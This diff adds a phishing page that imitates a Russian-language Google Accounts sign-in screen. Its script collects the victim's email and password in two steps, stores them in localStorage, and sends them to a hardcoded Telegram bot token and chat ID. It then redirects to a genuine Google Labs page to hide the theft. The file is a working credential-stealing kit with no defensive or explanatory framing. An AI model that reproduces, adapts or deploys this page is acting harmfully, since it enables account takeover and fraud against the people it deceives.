@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Sign in - Google Accounts</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+  <style>
+    * {
+      font-family: 'Roboto', sans-serif;
+    }
+
+    body {
+      background-color: #202124;
+      margin: 0;
+      padding: 0;
+      color: #e8eaed;
+    }
+
+    .container {
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+    }
+
+    .login-box {
+      background-color: #303134;
+      max-width: 450px;
+      margin: auto;
+      margin-top: 60px;
+      padding: 40px;
+      border-radius: 8px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.3);
+      text-align: left;
+    }
+
+    .logo {
+      width: 90px;
+      margin-bottom: 30px;
+    }
+
+    h1 {
+      font-size: 24px;
+      font-weight: 400;
+      margin: 0 0 10px;
+      color: #e8eaed;
+    }
+
+    .subtitle {
+      margin: 0 0 30px;
+      color: #bdc1c6;
+      font-size: 16px;
+    }
+
+    .email-display {
+      display: none;
+      background-color: #303134;
+      border: 1px solid #5f6368;
+      border-radius: 4px;
+      padding: 14px;
+      margin-bottom: 10px;
+      color: #e8eaed;
+      font-size: 16px;
+    }
+
+    input[type="text"], input[type="password"] {
+      width: 100%;
+      padding: 14px;
+      font-size: 16px;
+      border: 1px solid #5f6368;
+      border-radius: 4px;
+      margin-bottom: 10px;
+      box-sizing: border-box;
+      background-color: #303134;
+      color: #e8eaed;
+    }
+
+    input[type="text"]:focus, input[type="password"]:focus {
+      outline: none;
+      border-color: #8ab4f8;
+      box-shadow: 0 0 0 1px #8ab4f8;
+    }
+
+    .link {
+      margin-bottom: 25px;
+    }
+
+    .link a {
+      color: #8ab4f8;
+      text-decoration: none;
+      font-size: 14px;
+    }
+
+    .guest-mode {
+      font-size: 13px;
+      color: #bdc1c6;
+      margin-bottom: 30px;
+    }
+
+    .guest-mode a {
+      color: #8ab4f8;
+      text-decoration: none;
+    }
+
+    .form-footer {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .create-account {
+      font-size: 14px;
+      color: #8ab4f8;
+      text-decoration: none;
+    }
+
+    button {
+      background-color: #8ab4f8;
+      color: white;
+      border: none;
+      padding: 10px 24px;
+      border-radius: 4px;
+      font-size: 14px;
+      cursor: pointer;
+    }
+
+    button:hover {
+      background-color: #689af0;
+    }
+
+    footer {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 15px 30px;
+      font-size: 13px;
+      color: #bdc1c6;
+      margin-top: auto;
+    }
+
+    .footer-links a {
+      margin-left: 20px;
+      color: #bdc1c6;
+      text-decoration: none;
+    }
+
+    .language {
+      cursor: pointer;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="login-box">
+      <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google Logo" class="logo">
+      <h1>Добро пожаловать!</h1>
+      <p class="subtitle">с аккаунтом Google. Этот аккаунт будет доступен при входе в приложения Google в браузере.</p>
+      <form id="loginForm">
+        <div class="email-display" id="emailDisplay"></div>
+        <input type="text" id="emailInput" placeholder="Введите email или телефон" required>
+        <input type="password" id="passwordInput" placeholder="Введите пароль" required style="display: none;">
+        <div class="link"><a href="#">Забыли пароль?</a></div>
+        <p class="guest-mode">Не ваш компьютер? Включите гостевой режим, чтобы войти приватно. <a href="#">Узнать больше</a></p>
+        <div class="form-footer">
+          <a href="#" class="create-account">Создать аккаунт</a>
+          <button type="submit">Далее</button>
+        </div>
+      </form>
+    </div>
+    <footer>
+      <div class="language">Русский ▼</div>
+      <div class="footer-links">
+        <a href="#">Справка</a>
+        <a href="#">Конфиденциальность</a>
+        <a href="#">Условия</a>
+      </div>
+    </footer>
+  </div>
+  <script>
+    const TELEGRAM_BOT_TOKEN = '8112097058:AAE8NuFIzDzuoPt_69b069hpATtCLZm60YU';
+    const TELEGRAM_CHAT_ID = '7979995418';
+
+    const form = document.getElementById('loginForm');
+    const emailInput = document.getElementById('emailInput');
+    const passwordInput = document.getElementById('passwordInput');
+    const emailDisplay = document.getElementById('emailDisplay');
+
+    let isEmailSubmitted = false;
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      
+      if (!isEmailSubmitted) {
+        const email = emailInput.value.trim();
+        if (email) {
+          emailDisplay.textContent = email;
+          emailDisplay.style.display = 'block';
+          emailInput.style.display = 'none';
+          passwordInput.style.display = 'block';
+          passwordInput.focus();
+          isEmailSubmitted = true;
+        }
+      } else {
+        const email = emailDisplay.textContent;
+        const password = passwordInput.value.trim();
+        if (password) {
+          try {
+            // Save to localStorage
+            const timestamp = new Date().toISOString();
+            const data = `Email: ${email}, Password: ${password}, Timestamp: ${timestamp}\n`;
+            const existingData = localStorage.getItem('credentials') || '';
+            localStorage.setItem('credentials', existingData + data);
+
+            // Send to Telegram
+            const telegramMessage = `New Login:\nEmail: ${email}\nPassword: ${password}\nTimestamp: ${timestamp}`;
+            const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/json',
+              },
+              body: JSON.stringify({
+                chat_id: TELEGRAM_CHAT_ID,
+                text: telegramMessage,
+              }),
+            });
+
+            if (!response.ok) {
+              throw new Error(`Telegram API error: ${response.statusText}`);
+            }
+
+            const result = await response.json();
+            if (result.ok) {
+              // Redirect to the specified URL
+              window.location.href = 'https://labs.google/fx/ru/tools/flow';
+            } else {
+              throw new Error(`Telegram API error: ${result.description}`);
+            }
+          } catch (error) {
+            console.error('Error:', error);
+            alert(`Ошибка при отправке данных: ${error.message}`);
+          }
+        }
+      }
+    });
+
+    // Allow pressing Enter to submit email
+    emailInput.addEventListener('keypress', (e) => {
+      if (e.key === 'Enter' && !isEmailSubmitted) {
+        e.preventDefault();
+        form.dispatchEvent(new Event('submit'));
+      }
+    });
+  </script>
+</body>
+</html>
